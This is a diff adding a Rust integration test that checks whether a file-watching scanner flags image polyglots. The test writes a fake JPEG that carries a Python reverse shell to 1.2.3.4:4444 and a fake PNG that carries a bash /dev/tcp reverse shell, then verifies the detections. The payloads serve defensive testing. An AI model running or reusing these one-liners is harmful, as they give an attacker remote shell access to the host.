@@ -347,3 +347,98 @@ fn catches_code_added_after_empty_php_file_creation() {
     // Cleanup temp workspace.
     fs::remove_dir_all(root).ok();
 }
+
+#[test]
+fn detects_python_and_shell_polyglot_images() {
+    // Prepare watched directory for Python/shell scanner pipeline test.
+    let root = temp_dir("py-sh");
+    let watched = root.join("watched");
+    fs::create_dir_all(&watched).expect("watched dir");
+    let log_path = root.join("events.jsonl");
+    let config_path = root.join("config.json");
+    let config = format!(
+        r#"{{
+          "watch": [{{
+            "path": "{}",
+            "inspect_new_file_contents": true,
+            "scanners": ["php", "python", "shell"]
+          }}],
+          "log_file": "{}",
+          "max_scan_bytes": 1048576
+        }}"#,
+        watched.display(),
+        log_path.display()
+    );
+    fs::write(&config_path, config).expect("write config");
+
+    // Start watcher and wait for log/watches readiness.
+    let child = Command::new(env!("CARGO_BIN_EXE_rustwatch"))
+        .arg("--config")
+        .arg(&config_path)
+        .stdout(Stdio::null())
+        .stderr(Stdio::null())
+        .spawn()
+        .expect("spawn rustwatch");
+    assert!(wait_until(Duration::from_secs(2), || log_path.exists()));
+    thread::sleep(Duration::from_millis(300));
+
+    // JPEG containing a Python reverse shell payload.
+    let py_file = watched.join("looks_like_photo.jpg");
+    let mut jpeg = vec![0xFF, 0xD8, 0xFF, 0xE0, 0x00, 0x10];
+    jpeg.extend_from_slice(b"\nimport socket,subprocess,os;s=socket.socket();s.connect(('1.2.3.4',4444));os.dup2(s.fileno(),0);subprocess.call(['/bin/sh','-i'])\n");
+    fs::write(&py_file, jpeg).expect("write python polyglot");
+
+    // PNG containing a shell reverse shell payload.
+    let sh_file = watched.join("looks_like_image.png");
+    let mut png = b"\x89PNG\r\n\x1a\n".to_vec();
+    png.extend_from_slice(b"\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n");
+    fs::write(&sh_file, png).expect("write shell polyglot");
+
+    // Wait for two content events, then stop.
+    let got = wait_until(Duration::from_secs(4), || {
+        fs::read_to_string(&log_path)
+            .map(|t| t.lines().count() >= 2)
+            .unwrap_or(false)
+    });
+    thread::sleep(Duration::from_millis(100));
+    let text = fs::read_to_string(&log_path).unwrap_or_default();
+    stop_child(child);
+
+    // Verify Python and shell findings plus polyglot flags.
+    let events: Vec<serde_json::Value> = text
+        .lines()
+        .map(|line| serde_json::from_str(line).expect("valid json line"))
+        .collect();
+    assert!(got, "expected 2 events, got {}", events.len());
+    assert!(events.iter().any(|e| {
+        e["path"] == pstr(&py_file)
+            && e["magic"] == "jpeg"
+            && e["reasons"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .any(|r| r == "python:python_code")
+            && e["reasons"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .any(|r| r == "python:image_polyglot")
+    }));
+    assert!(events.iter().any(|e| {
+        e["path"] == pstr(&sh_file)
+            && e["magic"] == "png"
+            && e["reasons"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .any(|r| r == "shell:shell_code")
+            && e["reasons"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .any(|r| r == "shell:image_polyglot")
+    }));
+
+    // Cleanup temp workspace.
+    fs::remove_dir_all(root).ok();
+}
